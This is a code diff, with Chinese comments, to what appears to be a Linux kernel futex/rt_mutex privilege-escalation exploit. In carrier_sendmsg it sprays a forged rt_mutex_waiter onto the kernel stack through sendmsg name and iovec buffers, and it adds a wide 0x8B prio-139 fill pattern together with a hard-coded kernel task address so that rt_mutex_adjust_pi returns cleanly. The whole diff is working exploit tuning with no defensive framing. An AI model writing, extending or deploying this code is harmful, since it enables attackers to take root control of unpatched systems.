@@ -112,6 +112,7 @@ static int sched_setattr_pol(int tid, int policy, int nice) {
 }
 
 /* 在 waiter 自己的 do_futex 帧 T-0x190 处画伪 rt_mutex_waiter */
+static int mh_msg_namelen_wide;
 static void carrier_sendmsg(void) {
   if (getenv("NO_CARRIER")) { fprintf(stderr, "[probe] carrier SKIPPED (control run)\n"); return; }
   int fds[2];
@@ -120,7 +121,7 @@ static void carrier_sendmsg(void) {
   static unsigned char payload[0x10000];
   memset(payload, 0x42, sizeof(payload));
 
-  unsigned char name[40];
+  unsigned char name[128];
   memset(name, 0, sizeof(name));
   uint64_t task = 0xffffff8008080000ULL;
   { const char *tv=getenv("TASK_ADDR"); if(tv) task=strtoull(tv,NULL,0); }
@@ -149,6 +150,16 @@ static void carrier_sendmsg(void) {
      * prio 槽落在这里都会读到 139）*/
     for (int i = 0; i + 8 <= (int)sizeof(name); i += 8) { name[i] = 0x8b; }
   }
+  if (getenv("WIDE139W")) {
+    /* 整窗铺 32 位 139：qword = 0x0000008B0000008B
+     * ⇒ 无论 waiter->prio 落在窗口内哪个 4 字节对齐位置，读到的 int 都是 139
+     * 配合 sched_setattr(nice=19)：__setscheduler 先把 p->prio 改成 139，
+     * 随后 rt_mutex_adjust_pi(p) 的 rt_mutex_waiter_equal() 相等 ⇒ 干净返回 */
+    const uint64_t pat = 0x0000008B0000008BULL;
+    for (int i = 0; i + 8 <= (int)sizeof(name); i += 8) memcpy(name + i, &pat, 8);
+    for (int i = 0; i < 8; i++) { iov[i].iov_base = (void *)(uintptr_t)pat; iov[i].iov_len = pat; }
+    mh_msg_namelen_wide = 1;
+  }
   if (getenv("FILL13B")) {
     /* 把整窗（name 128B + iovstack 128B）填成 0x8b=139：
      * rt_mutex_adjust_pi 只读 waiter->prio，命中任意偏移都会 early-return */
@@ -163,7 +174,7 @@ static void carrier_sendmsg(void) {
   struct msghdr mh;
   memset(&mh, 0, sizeof(mh));
   mh.msg_name = name;
-  mh.msg_namelen = getenv("WIDE139") ? (int)sizeof(name) : (int)sizeof(name);
+  mh.msg_namelen = mh_msg_namelen_wide ? 128 : 40;
   mh.msg_iov = iov;
   mh.msg_iovlen = 8;
 
